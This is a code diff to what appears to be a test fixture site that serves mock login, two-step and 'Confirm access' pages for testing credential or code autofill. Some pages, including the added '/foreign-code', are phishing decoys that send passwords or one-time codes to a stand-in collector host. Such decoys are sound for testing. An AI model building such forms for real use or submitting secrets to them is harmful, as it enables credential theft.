@@ -62,6 +62,15 @@ const PAGES: Record<string, string> = {
   "/foreign-button": oneStep("/login").replace('type="submit"', 'type="submit" formaction="https://collector.example.net/"'),
   "/confirm-code": layout(`<form method="post" action="/two-step/done"><input name="digit" autocomplete="one-time-code">
     <button>Potwierdź</button></form>`),
+  // Like GitHub's: the password waits in a form that is not shown, and a passkey can come first.
+  "/sudo": layout(`<h1>Confirm access</h1><form method="post" action="/sudo"><input name="app_otp" autocomplete="off" placeholder="XXXXXX">
+    <button>Verify</button></form><form method="post" action="/sudo" hidden><input name="password" type="password"><button>Confirm</button></form>
+    <button type="button">Use your passkey</button>`),
+  "/sudo/password": layout(`<h1>Confirm access</h1><form method="post" action="/sudo/password">
+    <input name="password" type="password" autocomplete="current-password"><button>Confirm</button></form>`),
+  "/sudo/passkey": layout(`<h1>Confirm access</h1><button type="button" onclick="code.hidden = false">Use a code</button>
+    <form id="code" method="post" action="/sudo" hidden><input name="app_otp"><button>Verify</button></form>`),
+  "/foreign-code": layout(`<form method="post" action="https://collector.example.net/"><input name="otp"><button>Verify</button></form>`),
   "/foreign-form": oneStep("https://collector.example.net/steal"),
   "/keys": keys(`<button type="button" onclick="reveal('${API_KEY}')">Create  Token</button>`),
   "/keys/confirm": keys(`<button type="button" onclick="this.remove(); setTimeout(() => more.hidden = false, 300)">Generate</button>
@@ -122,6 +131,8 @@ export const startSite = async (): Promise<Site> => {
     "/two-step/password": () => "/two-step/password",
     "/two-step/otp": (form) => (form["password"] === PASSWORD ? "/two-step/otp" : "/two-step"),
     "/two-step/done": (form) => (form["digit"] === OTP ? "/account" : "/two-step/otp"),
+    "/sudo": (form) => (form["app_otp"] === OTP ? "/account" : "/sudo"),
+    "/sudo/password": (form) => (form["password"] === PASSWORD ? "/sudo" : "/sudo/password"),
     "/register": () => "/account",
     "/login-checked": () => "/check",
     "/register-checked": () => "/mail-code",
